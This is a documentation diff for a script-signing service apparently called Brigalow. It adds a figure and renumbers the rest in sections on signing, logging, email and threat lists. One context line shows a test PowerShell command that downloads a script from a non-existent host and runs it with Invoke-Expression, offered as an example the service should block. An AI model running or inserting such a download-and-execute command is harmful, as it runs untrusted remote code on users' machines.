@@ -24,6 +24,12 @@ This is what a signed script looks like:
 
 *Figure 1. A signed script, ready to download*
 
+This is what you see when you check it and run it on Windows 11:
+
+![Windows says a signed script is valid, and runs it](images/group-policy-check-and-run.png)
+
+*Figure 2. Windows says a signed script is valid, and runs it*
+
 This test script is safe, because the address doesn’t exist, but Brigalow should block it:
 
 ``` powershell
@@ -32,7 +38,7 @@ Invoke-Expression (Invoke-WebRequest "https://example.invalid/setup.ps1").Conten
 
 ![A blocked script. The page names the line that caused it](images/blocked.png)
 
-*Figure 2. A blocked script. The page names the line that caused it*
+*Figure 3. A blocked script. The page names the line that caused it*
 
 ## 10.2 Add timestamps
 
@@ -58,7 +64,7 @@ Without timestamps, every signature stops working when the certificate expires.
 
 ![How audit entries reach Microsoft Sentinel](images/azure-logging.png)
 
-*Figure 3. How audit entries reach Microsoft Sentinel*
+*Figure 4. How audit entries reach Microsoft Sentinel*
 
 Brigalow signs in as its managed identity and sends each entry to a **data collection endpoint**. A **data collection rule** checks who’s sending, then puts it in the table. There’s no password or key.
 
@@ -78,13 +84,13 @@ It can take a few minutes the first time.
 
 ![The Sentinel page once it’s connected](images/siem.png)
 
-*Figure 4. The Sentinel page once it’s connected*
+*Figure 5. The Sentinel page once it’s connected*
 
 ## 10.4 Send email
 
 ![How a reviewer hears about a script](images/mail-flow.png)
 
-*Figure 5. How a reviewer hears about a script*
+*Figure 6. How a reviewer hears about a script*
 
 You need a mailbox, an Exchange administrator, and Brigalow installed in Azure. These steps are for a mailbox in the same Microsoft Entra tenant as Brigalow. If yours is in another one, such as when email and Azure belong to different organisations, follow the next section instead.
 
@@ -123,7 +129,7 @@ Exchange can take between 30 minutes and 2 hours to notice a new permission. Unt
 
 ![The Email page once it’s working](images/email.png)
 
-*Figure 6. The Email page once it’s working*
+*Figure 7. The Email page once it’s working*
 
 ## 10.5 Send email from another tenant
 
@@ -173,7 +179,7 @@ To stop Brigalow sending, the mailbox’s tenant can delete the app from its **E
 
 ![How threat lists are used](images/threat-flow.png)
 
-*Figure 7. How threat lists are used*
+*Figure 8. How threat lists are used*
 
 1.  Ask the feed’s owner for the address of one collection, which ends in `/collections/<id>/`, and a username and password or a token.
 
@@ -206,7 +212,7 @@ To stop Brigalow sending, the mailbox’s tenant can delete the app from its **E
 
 ![The Threat lists page](images/threats.png)
 
-*Figure 8. The Threat lists page*
+*Figure 9. The Threat lists page*
 
 ## 10.7 Accept Office files with macros
 
@@ -218,7 +224,7 @@ People can then upload Word, Excel and PowerPoint files, and a reviewer reads ev
 
 ![The Scripts page when Office files are turned on](images/macro-scripts.png)
 
-*Figure 9. The Scripts page when Office files are turned on*
+*Figure 10. The Scripts page when Office files are turned on*
 
 > **Warning:** We’ve tested signed files in Office 2024, and in Excel in Microsoft 365 Apps. Do the test in SOP 19 with your own version before anyone relies on it.
 
@@ -233,6 +239,6 @@ People can then upload `.exe`, `.dll` and `.msi` files of up to 50 MB each. They
 
 ![The Scripts page when Office files and programs are both turned on](images/program-upload.png)
 
-*Figure 10. The Scripts page when Office files and programs are both turned on*
+*Figure 11. The Scripts page when Office files and programs are both turned on*
 
 > **Warning:** **Signing programs doesn’t stop unsigned ones.** Windows doesn’t check a program’s signature by itself. In our test, unsigned and altered programs still ran until App Control was on. We saw the same on Windows Server 2025 and Windows 11.
